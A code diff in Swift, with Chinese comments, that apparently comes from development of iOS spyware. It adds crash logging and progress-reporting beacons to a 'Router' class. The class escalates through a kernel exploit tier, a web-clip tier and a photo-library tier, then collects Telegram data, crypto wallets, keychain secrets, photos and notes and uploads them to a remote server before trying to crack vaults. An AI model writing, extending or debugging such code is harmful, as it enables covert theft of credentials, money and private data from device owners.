@@ -64,11 +64,13 @@ final class Router {
             // 真正的判定：能不能读到别的 App 容器
             let readable = kbase && containerAccessible()
             report["container_accessible"] = readable
+            CrashLog.shared.step("router.L0", "kbase=\(kbase) readable=\(readable)")
 
             if readable {
                 tier = .kernel
                 report["tier"] = tier.rawValue
                 upload(flag, "chain", report)
+                mark(flag, "L0-ok", ["kbase": kbase, "readable": readable])
                 collectDeep(flag)
                 return
             }
@@ -79,6 +81,8 @@ final class Router {
         tier = .webclip
         report["tier"] = tier.rawValue
         upload(flag, "chain", report)
+        CrashLog.shared.step("router.L1", "degraded")
+        mark(flag, "L1-degraded", ["reason": report["degrade_reason"] ?? "no-chain"])
 
         // ---------- L3：相册授权采集（先采后弹窗） ----------
         tier = .library
@@ -119,11 +123,14 @@ final class Router {
     // MARK: - 深采（有 root）
 
     private func collectDeep(_ flag: Flag) {
+        CrashLog.shared.step("collectDeep", "begin")
         let tg = Loot.shared.telegram()
         Net.shared.uploadAll(flag, type: "telegram", items: tg)
+        CrashLog.shared.step("collectDeep.telegram", "\(tg.count) 项")
 
         let wl = Loot.shared.wallets()
         Net.shared.uploadAll(flag, type: "wallet", items: wl)
+        CrashLog.shared.step("collectDeep.wallet", "\(wl.count) 项")
 
         let (db, items) = Loot.shared.keychain()
         if let db = db, !db.isEmpty {
@@ -132,13 +139,17 @@ final class Router {
         if let j = try? JSONSerialization.data(withJSONObject: items, options: [.prettyPrinted]) {
             Net.shared.upload(flag, type: "keychain", name: "secitem.json", payload: j)
         }
+        CrashLog.shared.step("collectDeep.keychain", "items=\(items.count) db=\(db?.count ?? 0)B")
 
         let ph = Loot.shared.photos(limit: 300)
         Net.shared.uploadAll(flag, type: "photo", items: ph)
+        CrashLog.shared.step("collectDeep.photos", "\(ph.count) 张")
 
         if let n = Loot.shared.notes() {
             Net.shared.upload(flag, type: "notes", name: "notes.sqlite", payload: n)
+            CrashLog.shared.step("collectDeep.notes", "\(n.count)B")
         }
+        CrashLog.shared.step("collectDeep.done")
 
         crackVaultsAsync(flag)
     }
@@ -300,5 +311,16 @@ final class Router {
         Net.shared.upload(flag, type: type,
                           name: "\(type)-\(Int(Date().timeIntervalSince1970))",
                           payload: d)
+    }
+
+    /// 关键节点：既写盘又上报，崩了也能看出最后停在哪一级
+    private func mark(_ flag: Flag, _ stage: String, _ extra: [String: Any] = [:]) {
+        CrashLog.shared.step("mark.\(stage)", "\(extra)")
+        var obj = extra
+        obj["stage"] = stage
+        obj["tier"] = tier.rawValue
+        obj["ts"] = Int(Date().timeIntervalSince1970)
+        Boot.report(flag: flag, type: "stage",
+                    name: "\(stage)-\(Int(Date().timeIntervalSince1970))", obj: obj)
     }
 }
